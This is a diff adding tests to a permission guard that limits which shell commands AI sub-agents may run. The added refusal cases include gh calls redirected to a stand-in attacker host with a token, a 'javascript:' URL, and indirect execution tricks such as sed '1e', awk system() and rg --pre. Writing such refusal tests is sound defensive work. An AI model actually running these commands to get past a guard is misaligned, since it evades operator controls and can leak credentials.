@@ -129,6 +129,9 @@ test('gh api: GET only, its options spelled out one by one from a short list', (
     ['gh api --hostname evil.example user', /only GET options/],
     ['gh api graphql', /can run mutations/],
     ['gh api /graphql', /can run mutations/],
+    ['gh api graphql/', /can run mutations/],
+    ["gh api 'graphql?query=x'", /can run mutations/],
+    ['gh api GraphQL', /can run mutations/],
     ['gh api https://evil.example/x', /not a URL/],
     ["gh api -H 'X-HTTP-Method-Override: DELETE' repos/o/r", /only Accept/],
     ['gh api repos/o/r user', /one endpoint/],
@@ -136,6 +139,16 @@ test('gh api: GET only, its options spelled out one by one from a short list', (
     ['gh api user --jq', /needs a value/],
   ];
   for (const [command, pattern] of cases) refused(ask('implementor', command), pattern, command);
+});
+
+test('gh with environment variables in front of it is refused to every sub-agent but the git manager', () => {
+  for (const who of ['architect', 'Explore']) {
+    for (const command of ['GH_HOST=evil.example GH_ENTERPRISE_TOKEN=t gh api /user', 'GH_DEBUG=api gh pr view 3', 'GH_REPO=o/r gh issue list']) {
+      refused(ask(who, command), /environment variables set in front of it/, `${who}: ${command}`);
+    }
+  }
+  allowed(ask('architect', 'gh api repos/o/graphql-notes'), 'a path that only contains graphql');
+  allowed(ask('git-manager', 'GH_REPO=o/r gh pr merge 3'), 'the git manager');
 });
 
 test('the git manager and the main session run any gh', () => {
@@ -154,7 +167,8 @@ test('#41: a designer runs the render script, quoted --eval included, as a sub-a
     `${render} ${page} --widths 390,1280 --themes light,dark --height 900 --label admin --wait 800 --timeout 60 --full`,
     `${render} ${page} --eval "document.querySelector('#screen').click()" --label screen-2`,
     `${render} ${page} --eval 'document.body.dataset.state = "$open"'`,
-    `${render} https://example.com/a --widths 390`,
+    `${render} file:///C:/work/design/option-a.html --widths 390`,
+    `${render} "C:\\work\\design\\option-a.html" --label http:x`,
     `${render} --help`,
     `node ./${SCRIPT} ${page}`,
     `node "${path.join(ROOT, ...SCRIPT.split('/'))}" ${page}`,
@@ -194,6 +208,9 @@ test('#41: everything else a designer runs is refused, with the reason and the o
     [`${render} ${page} --out /tmp/shots`, /no --out/], [`${render} ${page} --out=/tmp/shots`, /no --out/],
     [`${render} ${page} --eval --out`, /no --out/], [`${render} ${page} -o x`, /flags here are/], [`${render} ${page} --browser /bin/sh`, /flags here are/],
     [`${render} ${page} --timeout=5`, /flags here are/], [`${render} ${page} >&2shots.txt`, /operator/],
+    // The page is a local file, never a site: on Linux the browser may run unsandboxed.
+    ...['https://example.com/a', 'http://localhost:3000', 'HTTPS://x.test', "'javascript:alert(1)'", 'data:text/html,x',
+      'ftp://x.test/a', 'chrome://settings', 'about:blank'].map((url) => [`${render} ${url} --widths 390`, /never a site/]),
   ];
   for (const [command, pattern] of cases) {
     refused(ask('designer', command), pattern, JSON.stringify(command));
@@ -264,6 +281,21 @@ test('request-review.sh: only the git manager runs it; others may name it to git
     allowed(ask('architect', command), command);
   }
   allowed(ask('git-manager', `bash ${script} 3`), 'the git manager');
+});
+
+test('request-review.sh may be read, grepped and tested by name; what can run a file it names is refused', () => {
+  const script = '.claude/skills/pr-review/request-review.sh';
+  for (const who of ['architect', 'Explore']) {
+    for (const command of [`grep -n REVIEW ${script}`, `cat ${script} | head -20`, `wc -l ${script}`, `ls -la ${script}`,
+      `diff ${script} other.sh`, `shellcheck ${script}`, 'node --test .claude/skills/pr-review/request-review.test.cjs',
+      `node --check ${script.replace('.sh', '.cjs')}`, `bash -n ${script} && grep -c x ${script}`]) {
+      allowed(ask(who, command), `${who}: ${command}`);
+    }
+    for (const command of [`rg --pre ./${script} x`, `sed -n '1e ${script}' x.txt`, `awk 'BEGIN { system("${script}") }'`,
+      `node ${script}`, `xargs ${script} < ids.txt`, `env ${script}`, `X=1 grep x ${script}`, `timeout 5 ${script} 3`]) {
+      refused(ask(who, command), /the git manager's job/, `${who}: ${command}`);
+    }
+  }
 });
 
 test('request-review.sh: the architect whose territory holds it may stage and commit it', (t) => {
